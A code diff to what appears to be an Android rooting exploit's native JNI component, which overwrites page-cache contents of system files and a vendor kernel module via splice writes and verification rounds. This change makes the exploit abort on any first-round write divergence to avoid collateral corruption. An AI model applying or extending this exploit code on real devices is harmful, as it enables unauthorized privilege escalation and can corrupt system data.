@@ -433,7 +433,7 @@ static size_t patch_verify_pread(const char *path, const char *payload,
 
 /* o1s: write + verify + retry (loopback UDP can drop post-splice packets
  * before ESP decrypt; recompute IVs from current content each round). */
-static int g_round0_bad = 0; /* o1s: stray-write meter (see below) */
+static int g_round0_bad = 0; /* cumulative pre-arm first-round divergences, including vendor */
 static int patch_checked(const char *path, const char *payload, size_t len,
                          size_t foff, struct Reporter *reporter) {
     for (int round = 0; round < 5; round++) {
@@ -443,8 +443,13 @@ static int patch_checked(const char *path, const char *payload, size_t len,
         size_t bad = patch_verify_pread(path, payload, len, foff, reporter);
         REPORTLN("verify %s: %zu/%zu bad (round %d)", path, bad, len / 16,
                  round);
-        if (round == 0)
+        if (round == 0) {
             g_round0_bad += (int)bad;
+            if (bad) {
+                REPORTLN("round-0 divergence: %s bad=%zu cumulative=%d",
+                         path, bad, g_round0_bad);
+            }
+        }
         if (!bad)
             return 0;
         usleep(200000);
@@ -529,6 +534,13 @@ static int patch_ko(struct Reporter *reporter) {
             }
         }
         REPORTLN("verify: %zu/%zu bad blocks", bad, ko_len_padded / 16);
+        if (round == 0) {
+            g_round0_bad += (int)bad;
+            if (bad) {
+                REPORTLN("round-0 divergence: vendor df_self bad=%zu cumulative=%d",
+                         bad, g_round0_bad);
+            }
+        }
         if (!bad) {
             verified = 1;
             break;
@@ -808,6 +820,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     struct Reporter ro = {.env = env, .obj = reporter_obj}, *reporter = &ro;
 
     g_root_service_external = 0;
+    g_round0_bad = 0;
     __sync_synchronize();
     g_encap_port  = (int)encapPort;
     g_sender_port = (int)senderPort;
@@ -868,15 +881,14 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 
     REPORTLN("@phase native_stray_check");
     rc = 2;
-    /* o1s stray filter: round-0 mismatches mean splice blocks
-     * landed wrong (somewhere!); retries fix the TARGET files but the
-     * stray victims stay corrupt (zram BUG_ON #133-139 proven pattern).
-     * Abort disasters (>150 first-try bad blocks); the rest proceed at
-     * residual risk. This gate, not retries, decides trigger-worthiness.
-     */
-    REPORTLN("stray meter: %d round-0 bad blocks", g_round0_bad);
-    if (g_round0_bad > 150) {
-        REPORTLN("***ABORT***: page cache too confused (strays certain)");
+    /* A retry proves only the final target bytes. It cannot prove where an
+     * earlier write landed or that no collateral page was affected. Include
+     * the vendor bridge in the same cumulative meter as crash_dump/libbase
+     * and refuse to arm after ANY unresolved first-round divergence. */
+    REPORTLN("stray meter: %d cumulative round-0 bad blocks (crash_dump + vendor + libbase)",
+             g_round0_bad);
+    if (g_round0_bad != 0) {
+        REPORTLN("***ABORT***: unresolved first-round divergence; hook remains disarmed");
         rc = 3;
         goto done;
     }
